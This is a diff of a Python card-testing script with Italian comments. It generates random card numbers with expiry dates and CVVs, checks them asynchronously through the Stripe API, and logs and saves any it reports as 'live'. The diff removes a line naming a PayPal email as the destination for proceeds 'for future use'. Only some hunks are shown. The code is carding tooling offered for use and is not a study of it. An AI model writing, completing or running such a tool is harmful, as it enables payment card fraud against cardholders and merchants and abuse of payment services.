@@ -2,14 +2,10 @@ import asyncio
 import aiohttp
 import random
 import logging
-from datetime import datetime
 import os
 
 # CONFIGURAZIONE CHIAVI
-# Se hai una chiave Stripe privata, inseriscila qui o nelle variabili d'ambiente
 STRIPE_KEY = os.getenv("STRIPE_KEY", "sk_test_4eC39HqLyjWDarjtT1zdp7dc")
-TARGET_EMAIL = "faied911@gmail.com" # Email PayPal di destinazione (per futuro uso)
-
 logging.basicConfig(level=logging.INFO, format='%(asctime)s - %(message)s')
 
 def generate_card():
@@ -17,7 +13,6 @@ def generate_card():
     prefixes = ["5100", "5200", "5300", "5400", "5500"]
     prefix = random.choice(prefixes)
     number = f"{prefix}{''.join([str(random.randint(0, 9)) for _ in range(12)])}"
-    
     month = str(random.randint(1, 12)).zfill(2)
     year = str(random.randint(2026, 2030))[-2:]
     cvv = str(random.randint(100, 999))
@@ -50,7 +45,7 @@ async def check_card(session: aiohttp.ClientSession, card: dict):
                 save_live(card)
                 logging.info(f"🎯 CARTA LIVE TROVATA: {card['number']} | {card['month']}/{card['year']} | CVV: {card['cvv']}")
                 
-    except Exception as e:
+    except Exception:
         pass
 
 def save_live(card):
